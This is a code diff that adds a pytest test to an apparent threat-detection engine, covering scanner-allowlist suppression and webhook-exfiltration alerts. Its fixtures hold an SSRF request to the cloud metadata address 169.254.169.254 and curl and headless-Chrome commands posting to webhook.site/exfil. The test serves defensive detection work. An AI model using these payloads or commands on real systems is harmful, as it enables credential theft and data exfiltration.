@@ -460,3 +460,126 @@ def test_noise_reduction_hunt_only_kc_long_and_404_mcp_census(tmp_path: Path) ->
     a2 = h2.model_copy(update={"risk_score": 85, "alert_tier": "alert", "reasons": ["web_ssrf_or_upload_webshell"]})
     chains = correlate_kill_chains([h1, a2])
     assert len(chains) == 1 and chains[0].storyline_id == "KC-LONG-001"
+
+
+def test_scanner_allowlist_recon_suppression_and_webhook_dev_browser_guard(tmp_path: Path) -> None:
+    """Multi-tenant Phase-1 benchmark bug fixes + bypass resistance:
+    1. `--scanner-ip` suppresses expected authorized-scanner recon signals (OpenAPI/Swagger, 404/405/415,
+       nonexistent canary checks), while STILL alerting if that same scanner IP attempts SSRF or hits a canary.
+    2. Interactive dev browsers (`chrome.exe`, `postman`) on workstations visiting `webhook.site`/`requestbin`
+       produce 0 FPs, while servers, CLI tools (`curl`), headless browsers (`--headless`), and OAST domains
+       (`oast.live`, `interact.sh`) still alert immediately.
+    """
+    base_ts = "2026-12-03T20:00:0"
+
+    # 1a. Allowlisted weekly Nessus/Qualys web scan -> 0 FP when authorized_scanner_ips includes scanner CIDR
+    scanner_events = [
+        {
+            "timestamp": f"{base_ts}{i}Z",
+            "surface": "web_portal",
+            "source_host": "198.51.100.205",
+            "actor": "198.51.100.205",
+            "dest_host": "api.tenant.example",
+            "event_type": "http",
+            "http_method": m,
+            "http_path": p,
+            "user_agent": "Mozilla/5.0 (compatible; Nessus/10.7)",
+            "status_code": sc,
+        }
+        for i, (m, p, sc) in enumerate(
+            [
+                ("GET", "/openapi.json", 200),
+                ("GET", "/swagger.json", 200),
+                ("POST", "/api/v1/users", 415),
+                ("DELETE", "/api/v1/admin", 405),
+                ("GET", "/api/v1/nonexistent-check-01", 404),
+                ("GET", "/api/v1/nonexistent-check-02", 404),
+            ]
+        )
+    ]
+    p_scan = tmp_path / "allowlisted_nessus.jsonl"
+    p_scan.write_text("\n".join(json.dumps(e) for e in scanner_events) + "\n", encoding="utf-8")
+    # Without allowlist -> fires Risk 100
+    assert any(c.alert_tier == "alert" for c in scan_telemetry_file(p_scan))
+    # With allowlist -> 0 FPs
+    assert scan_telemetry_file(p_scan, authorized_scanner_ips=["198.51.100.205"]) == []
+
+    # 1b. Compromised allowlisted scanner attempting IMDS SSRF -> STILL alerts!
+    comp_events = scanner_events + [
+        {
+            "timestamp": "2026-12-03T20:00:09Z",
+            "surface": "web_portal",
+            "source_host": "198.51.100.205",
+            "actor": "198.51.100.205",
+            "dest_host": "api.tenant.example",
+            "event_type": "http",
+            "http_method": "GET",
+            "http_path": "/api/fetch?url=http://169.254.169.254/latest/meta-data/",
+            "user_agent": "Mozilla/5.0 (compatible; Nessus/10.7)",
+            "status_code": 200,
+        }
+    ]
+    p_comp = tmp_path / "compromised_scanner.jsonl"
+    p_comp.write_text("\n".join(json.dumps(e) for e in comp_events) + "\n", encoding="utf-8")
+    c_comp = scan_telemetry_file(p_comp, authorized_scanner_ips=["198.51.100.205"])
+    assert len(c_comp) == 1
+    assert "web_ssrf_or_upload_webshell" in c_comp[0].reasons
+    assert c_comp[0].alert_tier == "alert"
+
+    # 2a. Benign dev workstation interactive browser/Postman -> webhook.site -> 0 FP
+    benign_wh = [
+        {
+            "timestamp": "2026-12-03T20:05:01Z",
+            "surface": "web_portal",
+            "source_host": "wkstn-dev-01",
+            "actor": "jdev",
+            "dest_host": "webhook.site",
+            "event_type": "http",
+            "http_method": "GET",
+            "http_path": "/test-hook",
+            "process": "chrome.exe",
+            "status_code": 200,
+        },
+        {
+            "timestamp": "2026-12-03T20:05:05Z",
+            "surface": "web_portal",
+            "source_host": "laptop-eng-04",
+            "actor": "jdev",
+            "dest_host": "requestbin.com",
+            "event_type": "http",
+            "http_method": "POST",
+            "http_path": "/r/abc123",
+            "process": "Postman.exe",
+            "status_code": 200,
+        },
+    ]
+    p_wh_tn = tmp_path / "dev_webhook_tn.jsonl"
+    p_wh_tn.write_text("\n".join(json.dumps(e) for e in benign_wh) + "\n", encoding="utf-8")
+    assert scan_telemetry_file(p_wh_tn) == []
+
+    # 2b. Bypass resistance: server->webhook.site, workstation curl->webhook.site,
+    #     workstation headless chrome->webhook.site, and workstation chrome->oast.live MUST ALL ALERT!
+    malicious_wh_cases = [
+        ("srv_wh", "app-prod-01", "chrome.exe", "webhook.site", ""),
+        ("ws_curl", "wkstn-dev-01", "curl", "webhook.site", "curl -X POST https://webhook.site/exfil"),
+        ("ws_headless", "wkstn-dev-01", "chrome.exe", "webhook.site", "chrome.exe --headless --dump-dom https://webhook.site/x"),
+        ("ws_oast", "wkstn-dev-01", "chrome.exe", "abc123.oast.live", ""),
+    ]
+    for name, host, proc, dest, cmd in malicious_wh_cases:
+        ev = {
+            "timestamp": "2026-12-03T20:10:01Z",
+            "surface": "web_portal",
+            "source_host": host,
+            "actor": "user1",
+            "dest_host": dest,
+            "event_type": "http",
+            "http_method": "POST",
+            "http_path": "/exfil",
+            "process": proc,
+            "command_line": cmd,
+            "status_code": 200,
+        }
+        p_tp = tmp_path / f"{name}.jsonl"
+        p_tp.write_text(json.dumps(ev) + "\n", encoding="utf-8")
+        c_tp = scan_telemetry_file(p_tp)
+        assert any("webhook_exfil_egress" in c.reasons and c.alert_tier == "alert" for c in c_tp), f"Missed {name}: {c_tp}"
